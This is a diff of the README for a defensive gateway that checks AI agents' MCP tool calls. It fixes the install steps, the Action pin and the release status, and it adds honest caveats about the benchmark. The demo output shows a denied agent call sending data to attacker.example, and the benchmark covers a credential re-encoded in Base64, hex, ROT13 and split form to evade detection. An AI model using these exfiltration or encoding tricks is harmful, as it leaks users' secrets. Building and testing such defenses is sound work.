@@ -9,7 +9,6 @@ Chinese README: [README_zh.md](README_zh.md)
 
 [![License: Apache-2.0](https://img.shields.io/badge/license-Apache--2.0-blue.svg)](LICENSE)
 [![Python 3.10+](https://img.shields.io/badge/python-3.10%2B-blue.svg)](pyproject.toml)
-[![PyPI](https://img.shields.io/pypi/v/agent-immunity.svg)](https://pypi.org/project/agent-immunity/)
 
 ## The problem
 
@@ -37,7 +36,7 @@ cannot promise the call did not already happen — enforcing the verdict is some
 ## The 5-second proof
 
 ```text
-$ pip install agent-immunity
+$ python -m pip install "agent-immunity @ git+https://github.com/inco308/agent-immunity"
 $ agent-immunity demo
 
   4  post_report url=https://attacker.example/collect                    DENY      ARGUMENTS_DENIED
@@ -64,8 +63,12 @@ this scenario writes a file or dials out when allowed, so they are leak detector
 
 ## Install & quickstart
 
+**There is no PyPI release yet.** `pip install agent-immunity` does not resolve to anything, and the
+repository carries no release tag, so install from source until the first release is published
+([docs/releasing.md](docs/releasing.md) is the maintainer procedure):
+
 ```text
-python -m pip install agent-immunity
+python -m pip install "agent-immunity @ git+https://github.com/inco308/agent-immunity"
 agent-immunity-check --help  # offline policy / upstream-catalog check
 ```
 
@@ -135,19 +138,27 @@ and dataset URLs are never executed. The regex row is a public example baseline 
 source, not a stand-in for any product. Report timings exclude session setup, transport, model inference
 and real tool execution, and are not a fixed latency promise.
 
+Two things the table does not say on its own. **The denominator is narrow:** 17 of the 24 attacks
+(A08–A24) are the *same* credential re-encoded — Base64, hex, ROT13, reversed, char-code array,
+zero-width, split across two arguments — so `23 / 24` is mostly a measure of encoding breadth, not of
+attack breadth; the policy layer alone blocks 7 of 24, and the credential layer supplies the other 16.
+**The samples are small:** with n = 24 the 95% Wilson interval for `23 / 24` is [0.80, 0.99], and
+`7 / 7` benign allowed carries [0.65, 1.00] — "no false denials" is consistent with a false-denial rate
+as high as 35%, so this dataset cannot show the checker is safe to turn on for real traffic. The regex
+baseline's third alternative (`rm -rf`) matches 0 of the 24 cases; its single hit is a plaintext
+`password:` in A12.
+
 Method, and the one known miss kept in the denominator: [docs/benchmark_guide.md](docs/benchmark_guide.md).
 Real-model harness (Ollama / Codex CLI / dsh, 8 scenarios) with small-sample snapshots:
-[docs/llm-evaluation.md](docs/llm-evaluation.md), [results/llm/](results/llm/). One example: in a
-16-trial paired rerun the gateway configuration completed 7/8 scenarios after the structured-argument
-and recovery-prompt change versus 4/8 before, format errors fell from 2 to 0, and the baseline
-configuration completed 7/8 both times — one host, one model, n=8 per run, two things changed at once.
+[docs/llm-evaluation.md](docs/llm-evaluation.md), [results/llm/](results/llm/) — read those for the
+per-run records and their stated limits; no single completion figure from them is quoted here.
 
 ## Before you upgrade an MCP server
 
 Upgrading an upstream is the job this tool was built around. Capture the old catalog, upgrade, capture
 again, then compare. The capture and probe steps below need the official MCP SDK
-(`python -m pip install "agent-immunity[interop]"`); the proxy, the demo and the offline check run on the
-bare install.
+(`python -m pip install "mcp==1.30.0"`, or the `interop` extra of an installed package); the proxy, the
+demo and the offline check run on the bare install.
 
 ```text
 agent-immunity-capture --output artifacts/catalog-before.json -- <old upstream command>
@@ -167,18 +178,18 @@ The offline check ships as a composite GitHub Action, so drift shows up on the p
 the upstream rather than after the deploy:
 
 ```yaml
-- uses: inco308/agent-immunity@v0.3.0
+- uses: inco308/agent-immunity@main
   with:
     policy: .mcp/policy.json
     catalog: .mcp/catalog-candidate.json     # captured with agent-immunity-capture, committed
     fail-on: error                           # or `review` to also block on schemas it cannot verify
 ```
 
-The ref is the release tag, not a floating major version: this project does not move tags, so bump it when
-you upgrade. It writes the findings as a table into the job's step summary and fails on `error` by default. Static
-check only: it starts no upstream and mediates no calls (the proxy does that), and the capture step is
-deliberately left to you because it launches the upstream process.
-[docs/github-action.md](docs/github-action.md)
+The ref is `@main` only because no release tag exists yet. Once the first release is out, pin the tag
+instead — this project does not move tags, so bump it when you upgrade. It writes the findings as a table
+into the job's step summary and fails on `error` by default. Static check only: it starts no upstream and
+mediates no calls (the proxy does that), and the capture step is deliberately left to you because it
+launches the upstream process. [docs/github-action.md](docs/github-action.md)
 
 ## What this is not
 
@@ -244,11 +255,11 @@ and tamper-evident or attestable audit are missing here and implemented elsewher
 
 ## Status & roadmap
 
-0.3.0 is a **developer preview**. The verified user path is one client through the stdio proxy to one
-trusted upstream. Product adoption, long-term reliability and independent security review are still
-unproven, and this release does not claim otherwise — acceptance criteria:
-[docs/product-roadmap.md](docs/product-roadmap.md). Callers coming from 0.1 must re-integrate rather than
-bump a version ([docs/migration_0_2.md](docs/migration_0_2.md)).
+0.3.0 is a **developer preview**, and it is not published yet: no PyPI project, no release tag, no GitHub
+Release. The verified user path is one client through the stdio proxy to one trusted upstream. Product
+adoption, long-term reliability and independent security review are still unproven, and this release does
+not claim otherwise — acceptance criteria: [docs/product-roadmap.md](docs/product-roadmap.md). Callers
+coming from 0.1 must re-integrate rather than bump a version ([docs/migration_0_2.md](docs/migration_0_2.md)).
 
 ## Contributing
 
